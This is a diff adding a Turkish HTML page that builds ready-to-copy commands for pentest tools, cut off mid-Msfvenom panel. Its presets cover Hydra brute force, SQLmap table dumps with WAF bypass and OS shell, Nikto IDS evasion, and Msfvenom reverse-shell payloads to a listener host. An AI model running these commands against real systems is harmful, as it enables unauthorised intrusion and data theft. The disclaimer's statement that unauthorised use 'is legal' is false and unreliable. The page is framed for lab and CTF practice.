@@ -1,0 +1,1081 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Red Team Command Builder | CyberSec Lab</title>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;400;500;700&family=Rajdhani:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+:root{--bg:#030712;--bg1:#080f1e;--bg2:#0d1526;--cyan:#00f0ff;--purple:#bd00ff;--green:#00ff88;--red:#ff2244;--orange:#ff8c00;--yellow:#ffcc00;--t0:#fff;--t1:#b8cce0;--t2:#5a7a96;--border:rgba(0,240,255,.1);--border2:rgba(0,240,255,.2)}
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:'Rajdhani',sans-serif;background:var(--bg);color:var(--t1);min-height:100vh;padding:20px 16px}
+.container{max-width:1000px;margin:0 auto}
+.header{margin-bottom:24px}
+h1{font-size:22px;font-weight:700;color:var(--red);display:flex;align-items:center;gap:10px}
+h1::before{content:'◈';color:var(--purple)}
+.sub{font-size:12px;color:var(--t2);font-family:'JetBrains Mono',monospace;margin-top:4px}
+.warning{background:rgba(255,34,68,.08);border:1px solid rgba(255,34,68,.25);border-left:3px solid var(--red);border-radius:8px;padding:10px 14px;font-size:12px;color:var(--red);font-family:'JetBrains Mono',monospace;margin-bottom:20px}
+
+/* TOOL SELECTOR */
+.tool-tabs{display:flex;gap:6px;flex-wrap:wrap;margin-bottom:20px}
+.tool-tab{padding:8px 16px;border-radius:8px;border:1px solid var(--border);background:var(--bg1);color:var(--t2);cursor:pointer;font-size:12px;font-weight:700;transition:all .2s;display:flex;align-items:center;gap:6px;font-family:'Rajdhani',sans-serif}
+.tool-tab:hover{border-color:var(--border2);color:var(--t1)}
+.tool-tab.active{background:rgba(255,34,68,.12);border-color:var(--red);color:var(--red)}
+.tool-tab .tab-icon{font-size:14px}
+
+.panel{display:none}.panel.active{display:grid;grid-template-columns:340px 1fr;gap:16px}
+@media(max-width:700px){.panel.active{grid-template-columns:1fr}}
+
+/* OPTIONS PANEL */
+.options-card{background:var(--bg1);border:1px solid var(--border);border-radius:12px;padding:20px;height:fit-content;position:sticky;top:20px}
+.options-title{font-size:13px;color:var(--cyan);font-family:'JetBrains Mono',monospace;text-transform:uppercase;letter-spacing:1px;margin-bottom:16px;display:flex;align-items:center;gap:8px}
+.opt-group{margin-bottom:16px}
+.opt-label{font-size:11px;color:var(--t2);text-transform:uppercase;letter-spacing:.5px;font-family:'JetBrains Mono',monospace;margin-bottom:6px}
+.opt-desc{font-size:11px;color:var(--t2);line-height:1.5;margin-top:3px;font-style:italic}
+input[type=text],input[type=number],select{width:100%;background:var(--bg);border:1px solid var(--border);border-radius:6px;color:var(--t0);font-family:'JetBrains Mono',monospace;font-size:12px;padding:8px 12px;outline:none;transition:border-color .2s;margin-bottom:4px}
+input:focus,select:focus{border-color:var(--cyan)}
+.checkbox-group{display:flex;flex-direction:column;gap:6px}
+.checkbox-item{display:flex;align-items:flex-start;gap:8px;cursor:pointer;padding:6px 8px;border-radius:6px;border:1px solid transparent;transition:all .15s}
+.checkbox-item:hover{background:rgba(0,240,255,.04);border-color:var(--border)}
+.checkbox-item input{accent-color:var(--red);margin-top:2px;flex-shrink:0}
+.checkbox-item .ci-text{flex:1}
+.ci-name{font-size:12px;color:var(--t1);font-family:'JetBrains Mono',monospace;font-weight:500}
+.ci-flag{font-size:10px;color:var(--red);font-family:'JetBrains Mono',monospace;margin-left:6px;opacity:.8}
+.ci-desc{font-size:10px;color:var(--t2);margin-top:2px;line-height:1.4}
+
+/* OUTPUT PANEL */
+.output-card{background:var(--bg1);border:1px solid var(--border);border-radius:12px;padding:20px}
+.out-title{font-size:13px;color:var(--cyan);font-family:'JetBrains Mono',monospace;text-transform:uppercase;letter-spacing:1px;margin-bottom:14px}
+.cmd-display{background:var(--bg);border:1px solid var(--border2);border-radius:10px;padding:16px 18px;font-family:'JetBrains Mono',monospace;font-size:13px;color:var(--green);word-break:break-all;line-height:1.7;min-height:80px;position:relative;white-space:pre-wrap}
+.cmd-display .cmd-tool{color:var(--red);font-weight:700}
+.cmd-display .cmd-flag{color:var(--yellow)}
+.cmd-display .cmd-val{color:var(--cyan)}
+.copy-bar{display:flex;gap:8px;margin-top:10px;flex-wrap:wrap}
+.copy-btn{background:var(--bg2);color:var(--t2);border:1px solid var(--border);border-radius:6px;padding:7px 16px;font-size:12px;cursor:pointer;font-family:'JetBrains Mono',monospace;transition:all .2s}
+.copy-btn:hover{color:var(--cyan);border-color:var(--cyan)}
+.copy-btn.copied{color:var(--green);border-color:var(--green)}
+
+/* EXPLANATION */
+.explain-section{margin-top:20px}
+.explain-title{font-size:12px;color:var(--t2);text-transform:uppercase;letter-spacing:1px;font-family:'JetBrains Mono',monospace;margin-bottom:10px}
+.explain-table{width:100%;border-collapse:collapse}
+.explain-table tr{border-bottom:1px solid rgba(255,255,255,.04)}
+.explain-table tr:last-child{border-bottom:none}
+.explain-table td{padding:8px 10px;font-size:12px;vertical-align:top}
+.explain-table td:first-child{font-family:'JetBrains Mono',monospace;color:var(--yellow);white-space:nowrap;width:120px}
+.explain-table td:last-child{color:var(--t2);line-height:1.5}
+
+/* PRESET SECTION */
+.presets{margin-top:20px}
+.preset-title{font-size:12px;color:var(--t2);text-transform:uppercase;letter-spacing:1px;font-family:'JetBrains Mono',monospace;margin-bottom:8px}
+.preset-grid{display:grid;grid-template-columns:1fr 1fr;gap:6px}
+.preset-btn{background:var(--bg2);border:1px solid var(--border);border-radius:6px;padding:8px 10px;font-size:11px;cursor:pointer;text-align:left;transition:all .2s;color:var(--t1)}
+.preset-btn:hover{border-color:var(--red);color:var(--red)}
+.preset-btn strong{display:block;font-family:'JetBrains Mono',monospace;color:var(--orange);font-size:11px}
+</style>
+</head>
+<body>
+<div class="container">
+  <div class="header">
+    <h1>RED TEAM COMMAND BUILDER</h1>
+    <div class="sub">Pentest ve red team operasyonları için görsel komut üreticisi</div>
+  </div>
+
+  <div class="warning">
+    ⚠ Bu araç yalnızca yetkili pentest operasyonları, CTF yarışmaları ve lab ortamları içindir. İzinsiz sistemlere karşı kullanımı yasaldır.
+  </div>
+
+  <!-- TOOL TABS -->
+  <div class="tool-tabs">
+    <div class="tool-tab active" onclick="switchTool('nmap',this)"><span class="tab-icon">🔭</span>Nmap</div>
+    <div class="tool-tab" onclick="switchTool('sqlmap',this)"><span class="tab-icon">💉</span>SQLmap</div>
+    <div class="tool-tab" onclick="switchTool('gobuster',this)"><span class="tab-icon">📂</span>Gobuster</div>
+    <div class="tool-tab" onclick="switchTool('hydra',this)"><span class="tab-icon">🔑</span>Hydra</div>
+    <div class="tool-tab" onclick="switchTool('nikto',this)"><span class="tab-icon">🕷️</span>Nikto</div>
+    <div class="tool-tab" onclick="switchTool('ffuf',this)"><span class="tab-icon">🌪️</span>FFUF</div>
+    <div class="tool-tab" onclick="switchTool('msfvenom',this)"><span class="tab-icon">💀</span>Msfvenom</div>
+    <div class="tool-tab" onclick="switchTool('john',this)"><span class="tab-icon">🔓</span>John</div>
+    <div class="tool-tab" onclick="switchTool('hashcat',this)"><span class="tab-icon">⚡</span>Hashcat</div>
+    <div class="tool-tab" onclick="switchTool('wpscan',this)"><span class="tab-icon">🔍</span>WPScan</div>
+    <div class="tool-tab" onclick="switchTool('netcat',this)"><span class="tab-icon">🔗</span>Netcat</div>
+    <div class="tool-tab" onclick="switchTool('curl',this)"><span class="tab-icon">🌐</span>cURL</div>
+  </div>
+
+  <!-- NMAP -->
+  <div class="panel active" id="panel-nmap">
+    <div class="options-card">
+      <div class="options-title">⚙ Nmap Parametreleri</div>
+      <div class="opt-group">
+        <div class="opt-label">Hedef</div>
+        <input type="text" id="nmap-target" value="192.168.1.0/24" oninput="buildNmap()" placeholder="IP, CIDR veya domain">
+        <div class="opt-desc">Tek IP, aralık (192.168.1.1-50), CIDR veya domain</div>
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Port Aralığı</div>
+        <input type="text" id="nmap-ports" value="1-1000" oninput="buildNmap()" placeholder="80,443 veya 1-65535">
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Tarama Hızı</div>
+        <select id="nmap-timing" onchange="buildNmap()">
+          <option value="">Varsayılan (T3)</option>
+          <option value="-T0">T0 - Çok Yavaş (IDS kaçınma)</option>
+          <option value="-T1">T1 - Yavaş</option>
+          <option value="-T2">T2 - Nazik</option>
+          <option value="-T3">T3 - Normal</option>
+          <option value="-T4" selected>T4 - Agresif</option>
+          <option value="-T5">T5 - Çılgın</option>
+        </select>
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Seçenekler</div>
+        <div class="checkbox-group">
+          <label class="checkbox-item"><input type="checkbox" id="nmap-sv" checked onchange="buildNmap()"><div class="ci-text"><span class="ci-name">Servis Tespiti<span class="ci-flag">-sV</span></span><div class="ci-desc">Port arkasındaki servisi ve versiyonu tespit et</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="nmap-sc" checked onchange="buildNmap()"><div class="ci-text"><span class="ci-name">Default Scripts<span class="ci-flag">-sC</span></span><div class="ci-desc">Temel NSE scriptlerini çalıştır</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="nmap-o" checked onchange="buildNmap()"><div class="ci-text"><span class="ci-name">OS Tespiti<span class="ci-flag">-O</span></span><div class="ci-desc">İşletim sistemi tahmini</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="nmap-a" onchange="buildNmap()"><div class="ci-text"><span class="ci-name">Agresif Mod<span class="ci-flag">-A</span></span><div class="ci-desc">OS, versiyon, script ve traceroute</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="nmap-su" onchange="buildNmap()"><div class="ci-text"><span class="ci-name">UDP Tarama<span class="ci-flag">-sU</span></span><div class="ci-desc">UDP portlarını tara (yavaş)</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="nmap-pn" onchange="buildNmap()"><div class="ci-text"><span class="ci-name">Ping'i Atla<span class="ci-flag">-Pn</span></span><div class="ci-desc">Host discovery'yi devre dışı bırak</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="nmap-v" checked onchange="buildNmap()"><div class="ci-text"><span class="ci-name">Verbose<span class="ci-flag">-v</span></span><div class="ci-desc">Ayrıntılı çıktı</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="nmap-oN" onchange="buildNmap()"><div class="ci-text"><span class="ci-name">Çıktıyı Kaydet<span class="ci-flag">-oN</span></span><div class="ci-desc">Normal format dosyaya kaydet</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="nmap-vuln" onchange="buildNmap()"><div class="ci-text"><span class="ci-name">Zafiyet Tarama<span class="ci-flag">--script vuln</span></span><div class="ci-desc">Bilinen zafiyetleri tara</div></div></label>
+        </div>
+      </div>
+    </div>
+    <div class="output-card">
+      <div class="out-title">▸ Oluşturulan Komut</div>
+      <div class="cmd-display" id="nmap-cmd">nmap -sV -sC -O -T4 -v -p 1-1000 192.168.1.0/24</div>
+      <div class="copy-bar">
+        <button class="copy-btn" onclick="copyCmd('nmap-cmd',this)">📋 Kopyala</button>
+        <button class="copy-btn" onclick="copyCmd('nmap-cmd',this,'bash')">Copy as Bash</button>
+      </div>
+      <div class="presets">
+        <div class="preset-title">Hazır Senaryo</div>
+        <div class="preset-grid">
+          <button class="preset-btn" onclick="applyNmapPreset('recon')"><strong>Hızlı Keşif</strong>Tüm hostları bul</button>
+          <button class="preset-btn" onclick="applyNmapPreset('full')"><strong>Tam Tarama</strong>Tüm portlar + servis</button>
+          <button class="preset-btn" onclick="applyNmapPreset('stealth')"><strong>Gizli Tarama</strong>SYN + T1</button>
+          <button class="preset-btn" onclick="applyNmapPreset('web')"><strong>Web Servisleri</strong>80,443,8080,8443</button>
+          <button class="preset-btn" onclick="applyNmapPreset('vuln')"><strong>Zafiyet Tarama</strong>NSE vuln scripts</button>
+          <button class="preset-btn" onclick="applyNmapPreset('smb')"><strong>SMB/Windows</strong>445,139 + scripts</button>
+        </div>
+      </div>
+      <div class="explain-section">
+        <div class="explain-title">Parametre Açıklamaları</div>
+        <table class="explain-table" id="nmap-explain"></table>
+      </div>
+    </div>
+  </div>
+
+  <!-- SQLMAP -->
+  <div class="panel" id="panel-sqlmap">
+    <div class="options-card">
+      <div class="options-title">⚙ SQLmap Parametreleri</div>
+      <div class="opt-group">
+        <div class="opt-label">Hedef URL</div>
+        <input type="text" id="sql-url" value="http://target.com/page.php?id=1" oninput="buildSql()" placeholder="https://target.com/page.php?id=1">
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Hedef Parametre</div>
+        <input type="text" id="sql-param" value="id" oninput="buildSql()" placeholder="id, user, name...">
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Veritabanı</div>
+        <input type="text" id="sql-db" value="" oninput="buildSql()" placeholder="Boş bırakırsan otomatik tespit">
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Risk & Level</div>
+        <select id="sql-risk" onchange="buildSql()">
+          <option value="1">Risk 1 (Güvenli)</option>
+          <option value="2">Risk 2 (Orta)</option>
+          <option value="3">Risk 3 (Agresif)</option>
+        </select>
+        <select id="sql-level" onchange="buildSql()" style="margin-top:6px">
+          <option value="1">Level 1 (Az test)</option>
+          <option value="2">Level 2</option>
+          <option value="3" selected>Level 3 (Önerilen)</option>
+          <option value="4">Level 4</option>
+          <option value="5">Level 5 (Tüm testler)</option>
+        </select>
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Seçenekler</div>
+        <div class="checkbox-group">
+          <label class="checkbox-item"><input type="checkbox" id="sql-dbs" checked onchange="buildSql()"><div class="ci-text"><span class="ci-name">Veritabanlarını Listele<span class="ci-flag">--dbs</span></span><div class="ci-desc">Tüm DB isimlerini çek</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="sql-dump" onchange="buildSql()"><div class="ci-text"><span class="ci-name">Tablo Dump<span class="ci-flag">--dump</span></span><div class="ci-desc">Hedef tabloyu dışa aktar</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="sql-batch" checked onchange="buildSql()"><div class="ci-text"><span class="ci-name">Otomatik Onay<span class="ci-flag">--batch</span></span><div class="ci-desc">Tüm sorulara evet</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="sql-random-agent" checked onchange="buildSql()"><div class="ci-text"><span class="ci-name">Random User-Agent<span class="ci-flag">--random-agent</span></span><div class="ci-desc">WAF atlatma için rastgele UA</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="sql-tamper" onchange="buildSql()"><div class="ci-text"><span class="ci-name">Tamper Script<span class="ci-flag">--tamper=space2comment</span></span><div class="ci-desc">WAF bypass için payload dönüşümü</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="sql-forms" onchange="buildSql()"><div class="ci-text"><span class="ci-name">Form Tara<span class="ci-flag">--forms</span></span><div class="ci-desc">Sayfadaki form inputlarını tara</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="sql-os-shell" onchange="buildSql()"><div class="ci-text"><span class="ci-name">OS Shell<span class="ci-flag">--os-shell</span></span><div class="ci-desc">OS komut satırı erişimi dene</div></div></label>
+        </div>
+      </div>
+    </div>
+    <div class="output-card">
+      <div class="out-title">▸ Oluşturulan Komut</div>
+      <div class="cmd-display" id="sql-cmd">sqlmap -u "http://target.com/page.php?id=1" -p id --dbs --batch --random-agent --level 3</div>
+      <div class="copy-bar">
+        <button class="copy-btn" onclick="copyCmd('sql-cmd',this)">📋 Kopyala</button>
+      </div>
+      <div class="presets">
+        <div class="preset-title">Hazır Senaryo</div>
+        <div class="preset-grid">
+          <button class="preset-btn" onclick="applySqlPreset('basic')"><strong>Temel Tarama</strong>DB listesi çek</button>
+          <button class="preset-btn" onclick="applySqlPreset('dump')"><strong>Tam Dump</strong>Tüm tabloları dışa aktar</button>
+          <button class="preset-btn" onclick="applySqlPreset('waf')"><strong>WAF Bypass</strong>Tamper + UA</button>
+          <button class="preset-btn" onclick="applySqlPreset('blind')"><strong>Blind SQLi</strong>Time-based</button>
+        </div>
+      </div>
+      <div class="explain-section">
+        <div class="explain-title">Parametre Açıklamaları</div>
+        <table class="explain-table" id="sql-explain"></table>
+      </div>
+    </div>
+  </div>
+
+  <!-- GOBUSTER -->
+  <div class="panel" id="panel-gobuster">
+    <div class="options-card">
+      <div class="options-title">⚙ Gobuster Parametreleri</div>
+      <div class="opt-group">
+        <div class="opt-label">Mod</div>
+        <select id="gob-mode" onchange="buildGob()">
+          <option value="dir">dir - Dizin/Dosya Tarama</option>
+          <option value="dns">dns - Subdomain Tarama</option>
+          <option value="vhost">vhost - Virtual Host Tarama</option>
+          <option value="fuzz">fuzz - Fuzzing Modu</option>
+        </select>
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Hedef URL</div>
+        <input type="text" id="gob-url" value="http://target.com" oninput="buildGob()">
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Wordlist</div>
+        <select id="gob-wordlist" onchange="buildGob()">
+          <option value="/usr/share/wordlists/dirb/common.txt">dirb/common.txt (Hızlı)</option>
+          <option value="/usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt">dirbuster/medium (Kapsamlı)</option>
+          <option value="/usr/share/seclists/Discovery/Web-Content/raft-large-files.txt">SecLists/raft-large</option>
+          <option value="/usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt">SecLists/subdomains-5k</option>
+          <option value="custom">Özel...</option>
+        </select>
+        <input type="text" id="gob-custom-wl" placeholder="Özel wordlist yolu..." oninput="buildGob()" style="display:none;margin-top:6px">
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Uzantılar</div>
+        <input type="text" id="gob-ext" value="php,html,js,txt,bak" oninput="buildGob()" placeholder="php,html,txt">
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Thread Sayısı</div>
+        <input type="number" id="gob-threads" value="50" min="1" max="200" oninput="buildGob()">
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Seçenekler</div>
+        <div class="checkbox-group">
+          <label class="checkbox-item"><input type="checkbox" id="gob-k" checked onchange="buildGob()"><div class="ci-text"><span class="ci-name">SSL Doğrulamayı Atla<span class="ci-flag">-k</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="gob-s" onchange="buildGob()"><div class="ci-text"><span class="ci-name">Durum Kodu Filtrele<span class="ci-flag">-s 200,301,302</span></span><div class="ci-desc">Sadece başarılı sonuçlar</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="gob-o" onchange="buildGob()"><div class="ci-text"><span class="ci-name">Çıktıyı Kaydet<span class="ci-flag">-o gobuster.txt</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="gob-x" checked onchange="buildGob()"><div class="ci-text"><span class="ci-name">Uzantı Tara<span class="ci-flag">-x</span></span></div></label>
+        </div>
+      </div>
+    </div>
+    <div class="output-card">
+      <div class="out-title">▸ Oluşturulan Komut</div>
+      <div class="cmd-display" id="gob-cmd">gobuster dir -u http://target.com -w /usr/share/wordlists/dirb/common.txt -x php,html,js,txt,bak -t 50 -k</div>
+      <div class="copy-bar">
+        <button class="copy-btn" onclick="copyCmd('gob-cmd',this)">📋 Kopyala</button>
+      </div>
+      <div class="presets">
+        <div class="preset-title">Hazır Senaryo</div>
+        <div class="preset-grid">
+          <button class="preset-btn" onclick="applyGobPreset('fast')"><strong>Hızlı Dizin</strong>common.txt</button>
+          <button class="preset-btn" onclick="applyGobPreset('full')"><strong>Tam Tarama</strong>medium + uzantılar</button>
+          <button class="preset-btn" onclick="applyGobPreset('dns')"><strong>Subdomain</strong>DNS modu</button>
+          <button class="preset-btn" onclick="applyGobPreset('php')"><strong>PHP Sitesi</strong>PHP odaklı</button>
+        </div>
+      </div>
+      <div class="explain-section">
+        <div class="explain-title">Parametre Açıklamaları</div>
+        <table class="explain-table" id="gob-explain"></table>
+      </div>
+    </div>
+  </div>
+
+  <!-- HYDRA -->
+  <div class="panel" id="panel-hydra">
+    <div class="options-card">
+      <div class="options-title">⚙ Hydra Parametreleri</div>
+      <div class="opt-group">
+        <div class="opt-label">Hedef IP/Domain</div>
+        <input type="text" id="hyd-target" value="192.168.1.1" oninput="buildHyd()">
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Servis/Protokol</div>
+        <select id="hyd-service" onchange="buildHyd()">
+          <option value="ssh">SSH (22)</option>
+          <option value="ftp">FTP (21)</option>
+          <option value="http-post-form">HTTP POST Form</option>
+          <option value="http-get-form">HTTP GET Form</option>
+          <option value="smb">SMB (445)</option>
+          <option value="rdp">RDP (3389)</option>
+          <option value="mysql">MySQL (3306)</option>
+          <option value="mssql">MSSQL (1433)</option>
+          <option value="telnet">Telnet (23)</option>
+          <option value="pop3">POP3 (110)</option>
+          <option value="smtp">SMTP (25)</option>
+        </select>
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Kullanıcı Adı / Listesi</div>
+        <input type="text" id="hyd-user" value="admin" oninput="buildHyd()" placeholder="admin veya -L userlist.txt">
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Şifre Listesi</div>
+        <select id="hyd-passlist" onchange="buildHyd()">
+          <option value="/usr/share/wordlists/rockyou.txt">rockyou.txt</option>
+          <option value="/usr/share/seclists/Passwords/Common-Credentials/10-million-password-list-top-1000.txt">Top 1000</option>
+          <option value="custom">Özel...</option>
+        </select>
+        <input type="text" id="hyd-custom-pass" placeholder="Özel liste yolu..." oninput="buildHyd()" style="display:none;margin-top:6px">
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Thread Sayısı</div>
+        <input type="number" id="hyd-threads" value="16" min="1" max="64" oninput="buildHyd()">
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Seçenekler</div>
+        <div class="checkbox-group">
+          <label class="checkbox-item"><input type="checkbox" id="hyd-v" checked onchange="buildHyd()"><div class="ci-text"><span class="ci-name">Verbose<span class="ci-flag">-v</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="hyd-V" onchange="buildHyd()"><div class="ci-text"><span class="ci-name">Tüm Denemeleri Göster<span class="ci-flag">-V</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="hyd-f" checked onchange="buildHyd()"><div class="ci-text"><span class="ci-name">İlk Başarıda Dur<span class="ci-flag">-f</span></span><div class="ci-desc">Geçerli şifre bulununca dur</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="hyd-o" onchange="buildHyd()"><div class="ci-text"><span class="ci-name">Çıktıyı Kaydet<span class="ci-flag">-o hydra.txt</span></span></div></label>
+        </div>
+      </div>
+    </div>
+    <div class="output-card">
+      <div class="out-title">▸ Oluşturulan Komut</div>
+      <div class="cmd-display" id="hyd-cmd">hydra -l admin -P /usr/share/wordlists/rockyou.txt 192.168.1.1 ssh -t 16 -v -f</div>
+      <div class="copy-bar">
+        <button class="copy-btn" onclick="copyCmd('hyd-cmd',this)">📋 Kopyala</button>
+      </div>
+      <div class="presets">
+        <div class="preset-title">Hazır Senaryo</div>
+        <div class="preset-grid">
+          <button class="preset-btn" onclick="applyHydPreset('ssh')"><strong>SSH Brute Force</strong>admin + rockyou</button>
+          <button class="preset-btn" onclick="applyHydPreset('ftp')"><strong>FTP Brute Force</strong>anonymous dahil</button>
+          <button class="preset-btn" onclick="applyHydPreset('web')"><strong>Web Form</strong>HTTP POST login</button>
+          <button class="preset-btn" onclick="applyHydPreset('smb')"><strong>SMB / RDP</strong>Windows auth</button>
+        </div>
+      </div>
+      <div class="explain-section">
+        <div class="explain-title">Parametre Açıklamaları</div>
+        <table class="explain-table" id="hyd-explain"></table>
+      </div>
+    </div>
+  </div>
+
+  <!-- NIKTO -->
+  <div class="panel" id="panel-nikto">
+    <div class="options-card">
+      <div class="options-title">⚙ Nikto Parametreleri</div>
+      <div class="opt-group"><div class="opt-label">Hedef</div><input type="text" id="nik-target" value="http://target.com" oninput="buildNik()"></div>
+      <div class="opt-group"><div class="opt-label">Port</div><input type="text" id="nik-port" value="" oninput="buildNik()" placeholder="Boş=80/443 otomatik"></div>
+      <div class="opt-group">
+        <div class="opt-label">Seçenekler</div>
+        <div class="checkbox-group">
+          <label class="checkbox-item"><input type="checkbox" id="nik-ssl" onchange="buildNik()"><div class="ci-text"><span class="ci-name">SSL/HTTPS<span class="ci-flag">-ssl</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="nik-o" onchange="buildNik()"><div class="ci-text"><span class="ci-name">HTML Rapor<span class="ci-flag">-o nikto.html</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="nik-evasion" onchange="buildNik()"><div class="ci-text"><span class="ci-name">IDS Atlatma<span class="ci-flag">-evasion 1</span></span><div class="ci-desc">URL encode ile IDS bypass</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="nik-tuning" onchange="buildNik()"><div class="ci-text"><span class="ci-name">SQL/XSS Odaklı<span class="ci-flag">-Tuning 9</span></span><div class="ci-desc">SQL injection ve XSS testleri</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="nik-timeout" onchange="buildNik()"><div class="ci-text"><span class="ci-name">Timeout Artır<span class="ci-flag">-timeout 30</span></span></div></label>
+        </div>
+      </div>
+    </div>
+    <div class="output-card">
+      <div class="out-title">▸ Oluşturulan Komut</div>
+      <div class="cmd-display" id="nik-cmd">nikto -h http://target.com</div>
+      <div class="copy-bar"><button class="copy-btn" onclick="copyCmd('nik-cmd',this)">📋 Kopyala</button></div>
+      <div class="explain-section">
+        <div class="explain-title">Parametre Açıklamaları</div>
+        <table class="explain-table" id="nik-explain"></table>
+      </div>
+    </div>
+  </div>
+
+  <!-- FFUF -->
+  <div class="panel" id="panel-ffuf">
+    <div class="options-card">
+      <div class="options-title">⚙ FFUF Parametreleri</div>
+      <div class="opt-group"><div class="opt-label">Hedef URL (FUZZ keyword kullan)</div><input type="text" id="ffuf-url" value="http://target.com/FUZZ" oninput="buildFfuf()"></div>
+      <div class="opt-group"><div class="opt-label">Wordlist</div>
+        <select id="ffuf-wl" onchange="buildFfuf()">
+          <option value="/usr/share/wordlists/dirb/common.txt">common.txt</option>
+          <option value="/usr/share/seclists/Discovery/Web-Content/raft-large-words.txt">SecLists/raft-large</option>
+          <option value="/usr/share/seclists/Fuzzing/LFI/LFI-Jhaddix.txt">LFI Payloads</option>
+        </select>
+      </div>
+      <div class="opt-group"><div class="opt-label">Uzantılar</div><input type="text" id="ffuf-ext" value=".php,.html,.js" oninput="buildFfuf()"></div>
+      <div class="opt-group"><div class="opt-label">Thread</div><input type="number" id="ffuf-threads" value="40" oninput="buildFfuf()"></div>
+      <div class="opt-group">
+        <div class="opt-label">Filtrele</div>
+        <select id="ffuf-fc" onchange="buildFfuf()">
+          <option value="">Filtresiz</option>
+          <option value="-fc 404">404 hariç</option>
+          <option value="-fc 404,403">404,403 hariç</option>
+          <option value="-mc 200">Sadece 200</option>
+          <option value="-mc 200,301,302">200,301,302</option>
+        </select>
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Seçenekler</div>
+        <div class="checkbox-group">
+          <label class="checkbox-item"><input type="checkbox" id="ffuf-o" onchange="buildFfuf()"><div class="ci-text"><span class="ci-name">JSON Çıktı<span class="ci-flag">-o ffuf.json</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="ffuf-recursion" onchange="buildFfuf()"><div class="ci-text"><span class="ci-name">Recursive Tarama<span class="ci-flag">-recursion</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="ffuf-rate" onchange="buildFfuf()"><div class="ci-text"><span class="ci-name">Rate Limit<span class="ci-flag">-rate 100</span></span><div class="ci-desc">Saniyede max istek sayısı</div></div></label>
+        </div>
+      </div>
+    </div>
+    <div class="output-card">
+      <div class="out-title">▸ Oluşturulan Komut</div>
+      <div class="cmd-display" id="ffuf-cmd">ffuf -w /usr/share/wordlists/dirb/common.txt -u http://target.com/FUZZ -e .php,.html,.js -t 40</div>
+      <div class="copy-bar"><button class="copy-btn" onclick="copyCmd('ffuf-cmd',this)">📋 Kopyala</button></div>
+      <div class="explain-section">
+        <div class="explain-title">Parametre Açıklamaları</div>
+        <table class="explain-table" id="ffuf-explain"></table>
+      </div>
+    </div>
+  </div>
+
+  <!-- MSFVENOM -->
+  <div class="panel" id="panel-msfvenom">
+    <div class="options-card">
+      <div class="options-title">⚙ Msfvenom Parametreleri</div>
+      <div class="opt-group"><div class="opt-label">LHOST (Dinleyici IP)</div><input type="text" id="msf-lhost" value="10.10.14.1" oninput="buildMsf()"></div>
+      <div class="opt-group"><div class="opt-label">LPORT</div><input type="number" id="msf-lport" value="4444" oninput="buildMsf()"></div>
+      <div class="opt-group">
+        <div class="opt-label">Payload</div>
+        <select id="msf-payload" onchange="buildMsf()">
+          <option value="windows/x64/shell_reverse_tcp">Win x64 Shell Reverse TCP</option>
+          <option value="windows/x64/meterpreter/reverse_tcp">Win x64 Meterpreter</option>
+          <option value="windows/shell_reverse_tcp">Win x86 Shell</option>
+          <option value="linux/x64/shell_reverse_tcp">Linux x64 Shell</option>
+          <option value="linux/x64/meterpreter/reverse_tcp">Linux x64 Meterpreter</option>
+          <option value="osx/x64/shell_reverse_tcp">macOS Shell</option>
+          <option value="php/reverse_php">PHP Reverse Shell</option>
+          <option value="java/jsp_shell_reverse_tcp">JSP Shell</option>
+          <option value="python/shell_reverse_tcp">Python Shell</option>
+        </select>
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Format</div>
+        <select id="msf-format" onchange="buildMsf()">
+          <option value="exe">exe (Windows)</option>
+          <option value="elf">elf (Linux)</option>
+          <option value="raw">raw</option>
+          <option value="py">py (Python)</option>
+          <option value="php">php</option>
